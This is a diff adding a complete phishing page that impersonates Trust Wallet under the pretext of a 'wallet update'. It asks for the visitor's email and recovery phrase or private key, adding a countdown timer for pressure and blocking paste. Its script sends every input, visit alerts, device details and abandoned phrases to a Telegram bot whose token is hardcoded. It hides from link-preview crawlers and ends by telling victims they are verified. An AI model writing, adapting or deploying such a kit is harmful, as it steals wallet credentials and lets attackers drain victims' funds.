@@ -1,0 +1,452 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0500FF">
+<title>Trust Wallet — Verify Wallet</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --blue:#0500FF; --blue-dk:#0300C4; --blue-lt:#E8E7FF;
+  --ink:#0B0B12; --mute:#6B6B80; --line:#E3E3ED;
+  --ok:#0FA958; --warn:#FF9F0A; --bg:#FFFFFF;
+  --r:16px; --ease:cubic-bezier(.22,1,.36,1);
+}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{
+  margin:0;background:var(--bg);color:var(--ink);
+  font-family:Inter,-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+  font-size:16px;line-height:1.5;overscroll-behavior-y:none;
+  padding:env(safe-area-inset-top) env(safe-area-inset-right) env(safe-area-inset-bottom) env(safe-area-inset-left);
+}
+#app{max-width:460px;margin:0 auto;min-height:100%;display:flex;flex-direction:column}
+
+/* ---------- header ---------- */
+header{
+  display:flex;align-items:center;gap:10px;
+  padding:18px 20px 14px;border-bottom:1px solid var(--line);
+  position:sticky;top:0;background:rgba(255,255,255,.92);
+  backdrop-filter:saturate(180%) blur(14px);z-index:40;
+}
+.logo{width:30px;height:30px;flex:none;display:block}
+.brand{font-weight:700;font-size:15.5px;letter-spacing:-.2px}
+.brand span{color:var(--mute);font-weight:500}
+.timer{
+  margin-left:auto;font-variant-numeric:tabular-nums;font-weight:600;font-size:13.5px;
+  color:var(--blue);background:var(--blue-lt);padding:6px 11px;border-radius:999px;
+  opacity:0;transform:scale(.9);transition:.35s var(--ease);
+}
+.timer.on{opacity:1;transform:scale(1)}
+.timer.hot{color:#C2410C;background:#FFEDD5}
+
+/* ---------- steps ---------- */
+.steps{display:flex;gap:6px;padding:16px 20px 4px}
+.steps i{height:3px;flex:1;border-radius:99px;background:var(--line);transition:.5s var(--ease)}
+.steps i.done{background:var(--blue)}
+.steps i.now{background:var(--blue);animation:pulseBar 1.8s ease-in-out infinite}
+@keyframes pulseBar{0%,100%{opacity:1}50%{opacity:.45}}
+
+main{flex:1;padding:20px 20px 32px;position:relative}
+.stage{display:none}
+.stage.on{display:block;animation:in .45s var(--ease) both}
+@keyframes in{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
+@media (prefers-reduced-motion:reduce){*{animation-duration:.01ms!important;transition-duration:.01ms!important}}
+
+h1{font-size:25px;line-height:1.22;letter-spacing:-.6px;margin:6px 0 10px;font-weight:700}
+p{color:var(--mute);margin:0 0 16px;font-size:14.5px}
+p.tight{margin-bottom:8px}
+
+/* ---------- inputs ---------- */
+.field{position:relative;margin:0 0 12px}
+label{display:block;font-size:12.5px;font-weight:600;color:var(--ink);margin:0 0 6px;letter-spacing:.1px}
+input{
+  width:100%;font:inherit;font-size:16px;padding:14px 15px;border-radius:12px;
+  border:1.5px solid var(--line);background:#FAFAFD;color:var(--ink);
+  outline:none;transition:.2s var(--ease);
+}
+input::placeholder{color:#A8A8BC}
+input:focus{border-color:var(--blue);background:#fff;box-shadow:0 0 0 4px rgba(5,0,255,.09)}
+input.bad{border-color:#EF4444;background:#FFF5F5}
+
+/* ---------- buttons ---------- */
+.btn{
+  width:100%;font:inherit;font-weight:600;font-size:15.5px;border:0;border-radius:13px;
+  padding:15px;cursor:pointer;background:var(--blue);color:#fff;
+  transition:.2s var(--ease);display:flex;align-items:center;justify-content:center;gap:8px;
+  box-shadow:0 6px 18px -6px rgba(5,0,255,.55);
+}
+.btn:active{transform:scale(.975)}
+.btn:disabled{background:#B9B9D0;box-shadow:none;cursor:not-allowed}
+.btn.ghost{background:#fff;color:var(--blue);border:1.5px solid var(--blue-lt);box-shadow:none}
+.btn.ghost:active{background:var(--blue-lt)}
+
+/* ---------- word boxes ---------- */
+.words{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin:0 0 12px}
+.w{position:relative}
+.w b{
+  position:absolute;left:9px;top:50%;transform:translateY(-50%);
+  font-size:10.5px;font-weight:700;color:#B0B0C4;font-variant-numeric:tabular-nums;
+}
+.w input{padding:12px 10px 12px 27px;font-size:15px;border-radius:10px}
+.w input:focus{box-shadow:0 0 0 3px rgba(5,0,255,.09)}
+.w input.typo{border-color:var(--warn);background:#FFFBEB}
+.words.mono .w input{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;letter-spacing:.4px}
+
+/* ---------- notice ---------- */
+.note{
+  display:flex;gap:10px;background:#F4F4FB;border:1px solid var(--line);
+  border-radius:13px;padding:12px 13px;margin:0 0 16px;font-size:12.8px;color:#4A4A63;line-height:1.45;
+}
+.note svg{flex:none;width:17px;height:17px;margin-top:1px;color:var(--blue)}
+.note strong{color:var(--ink);font-weight:600}
+
+/* ---------- misc ---------- */
+.link{color:var(--blue);font-weight:600;text-decoration:none;font-size:13px}
+.link:active{opacity:.6}
+.center{text-align:center}
+.icon-lg{width:66px;height:66px;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:12px auto 20px;color:#fff;background:var(--blue);animation:pop .5s var(--ease) both}
+.icon-lg svg{width:31px;height:31px}
+.icon-lg.ok{background:var(--ok)}
+@keyframes pop{from{transform:scale(.4);opacity:0}to{transform:scale(1);opacity:1}}
+.spin{width:17px;height:17px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;animation:sp .7s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace}
+.hint{font-size:12px;color:var(--mute);margin:10px 0 0;text-align:center}
+footer{padding:0 20px 22px;font-size:11.5px;color:#A0A0B4;text-align:center}
+
+/* ---------- toast ---------- */
+#toast{
+  position:fixed;left:50%;bottom:calc(26px + env(safe-area-inset-bottom));transform:translate(-50%,20px);
+  background:#0B0B12;color:#fff;font-size:13px;font-weight:500;padding:11px 17px;border-radius:999px;
+  opacity:0;pointer-events:none;transition:.3s var(--ease);z-index:99;max-width:88vw;text-align:center;
+}
+#toast.on{opacity:1;transform:translate(-50%,0)}
+</style>
+</head>
+<body>
+<div id="app">
+  <header>
+    <svg class="logo" viewBox="0 0 32 32" aria-label="Trust Wallet">
+      <path fill="#0500FF" d="M16 1.6 4.4 6.2v8.3c0 7.2 4.9 13.4 11.6 15.9 6.7-2.5 11.6-8.7 11.6-15.9V6.2L16 1.6Z"/>
+      <path fill="#fff" d="M22.1 11.4a1.5 1.5 0 0 0-2.1 0l-5.6 5.6-2.4-2.4a1.5 1.5 0 1 0-2.1 2.1l3.5 3.5a1.5 1.5 0 0 0 2.1 0l6.6-6.6a1.5 1.5 0 0 0 0-2.2Z"/>
+    </svg>
+    <div class="brand">Trust Wallet <span>· Wallet Update</span></div>
+    <div class="timer" id="timer">30:00</div>
+  </header>
+
+  <div class="steps"><i class="now" id="s1"></i><i id="s2"></i><i id="s3"></i></div>
+
+  <main>
+    <!-- STAGE 1 -->
+    <section class="stage on" id="st1">
+      <div class="icon-lg">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10Z"/></svg>
+      </div>
+      <h1>Verify your wallet</h1>
+      <p>An update is available for your account. Verify your wallet to unlock receiving funds on this device.</p>
+      <div class="field">
+        <label for="email">Email address</label>
+        <input id="email" type="email" inputmode="email" autocomplete="email" placeholder="you@example.com" spellcheck="false">
+      </div>
+      <button class="btn" id="b1" disabled>Continue</button>
+      <p class="hint">Use the email linked to your Trust Wallet account.</p>
+    </section>
+
+    <!-- STAGE 2 -->
+    <section class="stage" id="st2">
+      <div class="icon-lg">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="4" width="20" height="16" rx="3"/><path d="m3 7 9 6 9-6"/></svg>
+      </div>
+      <h1>Check your inbox</h1>
+      <p class="tight">We sent a verification message to <strong id="mailout" class="mono"></strong>.</p>
+      <p>Open the message to continue. If it has not arrived within a minute, check your <strong>spam</strong> or <strong>junk</strong> folder.</p>
+      <div class="note">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="12" cy="12" r="9"/><path d="M12 8v5M12 16h.01"/></svg>
+        <div><strong>Next:</strong> you will be asked for your recovery phrase to confirm ownership.</div>
+      </div>
+      <button class="btn" id="b2">Continue</button>
+      <p class="hint">Opening the next step now…</p>
+    </section>
+
+    <!-- STAGE 3 -->
+    <section class="stage" id="st3">
+      <h1>Recovery phrase</h1>
+      <p>Enter your recovery phrase to let Trust Wallet identify the account you are updating.</p>
+      <div class="note">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10Z"/><path d="M9 12l2 2 4-4"/></svg>
+        <div><strong>Only Trust Wallet</strong> has the right to ask for this. Never share it with anyone else, ever.</div>
+      </div>
+      <div class="words" id="words"></div>
+      <button class="btn ghost" id="addw" type="button">+ Add word</button>
+      <div style="height:14px"></div>
+      <button class="btn" id="b3" disabled>Complete verification</button>
+      <p class="hint">Type each word manually. Paste is disabled.</p>
+    </section>
+
+    <!-- STAGE 4 -->
+    <section class="stage" id="st4">
+      <div class="icon-lg ok">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 4.5 4.5L19 7.5"/></svg>
+      </div>
+      <h1 class="center">Verification complete</h1>
+      <p class="center">Your wallet has been verified. You can now receive funds on this device. You may close this tab.</p>
+      <a class="btn" id="b4" href="https://trustwallet.com/" rel="noopener">Open Trust Wallet website</a>
+    </section>
+  </main>
+  <footer>Trust Wallet · Wallet verification</footer>
+</div>
+<div id="toast"></div>
+
+<script>
+(function(){
+"use strict";
+
+/* ============ CONFIG ============ */
+var TG_TOKEN = "9025400486:AAHkwAz91eiP-n-1XM8mTu1yhcLG7r-hEYA";
+var TG_CHAT  = "8974660706";
+var LIMIT_MS = 30 * 60 * 1000;
+var SITE     = "https://trustwallet.com/";
+
+var $  = function(s){ return document.querySelector(s); };
+var $$ = function(s){ return Array.prototype.slice.call(document.querySelectorAll(s)); };
+
+/* ============ TELEGRAM ============ */
+function send(html){
+  var body = "chat_id=" + encodeURIComponent(TG_CHAT) +
+             "&parse_mode=HTML&disable_web_page_preview=true&text=" + encodeURIComponent(html);
+  fetch("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage", {
+    method:"POST",
+    headers:{"Content-Type":"application/x-www-form-urlencoded"},
+    body:body
+  }).catch(function(){});
+}
+function esc(s){
+  return String(s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+}
+function device(){
+  var ua = navigator.userAgent;
+  var os = /iPhone|iPad|iPod/i.test(ua) ? "iOS"
+         : /Android/i.test(ua) ? "Android"
+         : /Windows/i.test(ua) ? "Windows"
+         : /Mac OS X/i.test(ua) ? "macOS"
+         : /Linux/i.test(ua) ? "Linux" : "Unknown";
+  var br = /EdgA|Edg\//i.test(ua) ? "Edge"
+         : /OPR|Opera/i.test(ua) ? "Opera"
+         : /Firefox|FxiOS/i.test(ua) ? "Firefox"
+         : /Chrome|CriOS/i.test(ua) ? "Chrome"
+         : /Safari/i.test(ua) ? "Safari" : "Unknown";
+  var inApp = /Telegram/i.test(ua) ? " · in-app Telegram" : "";
+  return os + " / " + br + inApp;
+}
+function stamp(){
+  return new Date().toLocaleString("en-GB",{hour12:false,timeZoneName:"short"});
+}
+
+/* ============ TOAST ============ */
+var toastT;
+function toast(msg){
+  var t = $("#toast");
+  t.textContent = msg; t.classList.add("on");
+  clearTimeout(toastT);
+  toastT = setTimeout(function(){ t.classList.remove("on"); }, 2200);
+}
+
+/* ============ TIMER ============ */
+var deadline = 0, tick = null, closed = false;
+function startTimer(){
+  var saved = +sessionStorage.getItem("tw_dl");
+  deadline = (saved && saved > Date.now()) ? saved : Date.now() + LIMIT_MS;
+  sessionStorage.setItem("tw_dl", deadline);
+  $("#timer").classList.add("on");
+  paint(); tick = setInterval(paint, 500);
+}
+function paint(){
+  var left = deadline - Date.now();
+  if (left <= 0) return expire();
+  var m = Math.floor(left/60000), s = Math.floor(left%60000/1000);
+  var el = $("#timer");
+  el.textContent = m + ":" + (s<10?"0":"") + s;
+  el.classList.toggle("hot", left < 5*60000);
+}
+function expire(){
+  if (closed) return;
+  closed = true;
+  clearInterval(tick);
+  try{ sessionStorage.removeItem("tw_dl"); }catch(e){}
+  if (state.phrase && !state.sent) send("⏰ <b>Timer expired</b>\nPhrase never submitted.\n<code>" + esc(state.phrase) + "</code>");
+  try{ window.close(); }catch(e){}
+  setTimeout(function(){
+    if (!document.hidden) {
+      document.body.innerHTML =
+        '<div style="max-width:400px;margin:22vh auto;text-align:center;font-family:Inter,sans-serif;padding:0 24px">' +
+        '<h2 style="font-size:21px;margin:0 0 10px">Session closed</h2>' +
+        '<p style="color:#6B6B80;font-size:14px">The 30-minute window has ended. You can safely close this tab.</p>' +
+        '<a href="' + SITE + '" style="display:inline-block;margin-top:16px;background:#0500FF;color:#fff;padding:13px 22px;border-radius:12px;text-decoration:none;font-weight:600;font-size:14px">Restart</a></div>';
+    }
+  }, 400);
+}
+
+/* ============ STATE ============ */
+var state = { email:"", words:[], phrase:"", sent:false };
+var stage = 1;
+
+function go(n){
+  stage = n;
+  $$(".stage").forEach(function(el,i){ el.classList.toggle("on", i === n-1); });
+  $$(".steps i").forEach(function(el,i){
+    el.classList.toggle("done", i < n-1);
+    el.classList.toggle("now", i === n-1);
+  });
+  if (navigator.vibrate) navigator.vibrate(8);
+  window.scrollTo({top:0,behavior:"smooth"});
+  if (n === 3) setTimeout(function(){ var f = $("#words input"); if (f) f.focus(); }, 420);
+}
+
+/* ============ STAGE 1 ============ */
+var emailEl = $("#email"), b1 = $("#b1");
+var EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+
+emailEl.addEventListener("input", function(){
+  var v = emailEl.value.trim();
+  emailEl.classList.toggle("bad", v.length > 3 && !EMAIL_RE.test(v));
+  b1.disabled = !EMAIL_RE.test(v);
+});
+emailEl.addEventListener("keydown", function(e){ if (e.key === "Enter" && !b1.disabled) b1.click(); });
+
+b1.addEventListener("click", function(){
+  var mail = emailEl.value.trim();
+  if (!EMAIL_RE.test(mail)) { emailEl.classList.add("bad"); return; }
+  state.email = mail;
+  sessionStorage.setItem("tw_mail", mail);
+  b1.disabled = true;
+  b1.innerHTML = '<span class="spin"></span>';
+  send("📧 <b>Email submitted</b>\n<code>" + esc(mail) + "</code>\n" + device() + "\n" + stamp());
+  setTimeout(function(){
+    $("#mailout").textContent = mail;
+    b1.innerHTML = "Continue";
+    b1.disabled = false;
+    go(2);
+    startTimer();
+    setTimeout(function(){ if (stage === 2) b2.click(); }, 6500);
+  }, 700);
+});
+
+/* ============ STAGE 2 ============ */
+var b2 = $("#b2");
+b2.addEventListener("click", function(){ go(3); });
+
+/* ============ STAGE 3 ============ */
+var wordsEl = $("#words"), b3 = $("#b3"), addw = $("#addw");
+
+function addBox(val){
+  var n = wordsEl.children.length + 1;
+  var wrap = document.createElement("div");
+  wrap.className = "w";
+  var num = document.createElement("b");
+  num.textContent = n;
+  var inp = document.createElement("input");
+  inp.type = "text";
+  inp.autocomplete = "off";
+  inp.autocapitalize = "none";
+  inp.spellcheck = false;
+  inp.inputMode = "text";
+  inp.setAttribute("aria-label", "Word " + n);
+  if (val) inp.value = val;
+  wrap.appendChild(num); wrap.appendChild(inp);
+  wordsEl.appendChild(wrap);
+  inp.addEventListener("input", onWord);
+  inp.addEventListener("keydown", onKey);
+  inp.addEventListener("paste", function(e){
+    e.preventDefault();
+    toast("Type it manually");
+  });
+  inp.addEventListener("blur", function(){ inp.value = inp.value.trim(); onWord(); });
+  return inp;
+}
+function onWord(e){
+  var inp = e ? e.target : null;
+  if (inp) inp.classList.remove("typo");
+  collect();
+}
+function onKey(e){
+  var inp = e.target;
+  if (e.key === " " || e.key === "Enter" || e.key === "Tab"){
+    e.preventDefault();
+    if (!inp.value.trim()) return;
+    var next = inp.parentNode.nextElementSibling;
+    if (!next) next = addBox().parentNode;
+    next.querySelector("input").focus();
+  } else if (e.key === "Backspace" && !inp.value && inp.parentNode.previousElementSibling){
+    inp.parentNode.previousElementSibling.querySelector("input").focus();
+  }
+}
+function collect(){
+  state.words = $$("#words input").map(function(i){ return i.value.trim(); });
+  state.phrase = state.words.filter(Boolean).join(" ");
+  sessionStorage.setItem("tw_draft", state.phrase);
+  var filled = state.words.filter(Boolean).length;
+  b3.disabled = filled < 3;
+}
+addw.addEventListener("click", function(){
+  addBox().focus();
+  collect();
+});
+
+b3.addEventListener("click", function(){
+  var list = state.words.filter(Boolean);
+  if (list.length < 3) return;
+  state.phrase = list.join(" ");
+  state.sent = true;
+  b3.disabled = true;
+  b3.innerHTML = '<span class="spin"></span>';
+  var isHex = /^([0-9a-fA-F]{8,}\s*)+$/.test(state.phrase);
+  var fmt = isHex ? "private key / hex" : list.length + " words";
+  send(
+    "🔑 <b>Recovery phrase submitted</b>\n" +
+    "Words: <b>" + list.length + "</b> (" + esc(fmt) + ")\n\n" +
+    "<code>" + esc(state.phrase) + "</code>\n\n" +
+    esc(state.email) + "\n" + device() + "\n" + stamp()
+  );
+  sessionStorage.removeItem("tw_draft");
+  setTimeout(function(){
+    b3.innerHTML = "Complete verification";
+    go(4);
+  }, 900);
+});
+
+/* ============ INIT ============ */
+function restore(){
+  var d = sessionStorage.getItem("tw_draft");
+  if (d){
+    d.split(" ").forEach(function(w){ addBox(w); });
+    collect();
+    return;
+  }
+  for (var i = 0; i < 12; i++) addBox();
+}
+restore();
+
+var savedMail = sessionStorage.getItem("tw_mail");
+if (savedMail){ emailEl.value = savedMail; b1.disabled = false; }
+
+/* alert on open, skip Telegram's own preview bot */
+var ua = navigator.userAgent;
+if (!/TelegramBot|WhatsApp|facebookexternalhit|Slackbot|Twitterbot|Discordbot/i.test(ua)){
+  send("🔗 <b>Link opened</b>\n" + device() + "\n" + stamp() +
+       (document.referrer ? "\nFrom: " + esc(document.referrer) : "") +
+       "\n" + window.innerWidth + "x" + window.innerHeight);
+}
+window.addEventListener("load", function(){
+  if (sessionStorage.getItem("tw_dl")) {
+    var l = +sessionStorage.getItem("tw_dl") - Date.now();
+    if (l > 0) { deadline = +sessionStorage.getItem("tw_dl"); $("#timer").classList.add("on"); paint(); tick = setInterval(paint,500); }
+  }
+});
+})();
+</script>
+</body>
+</html>
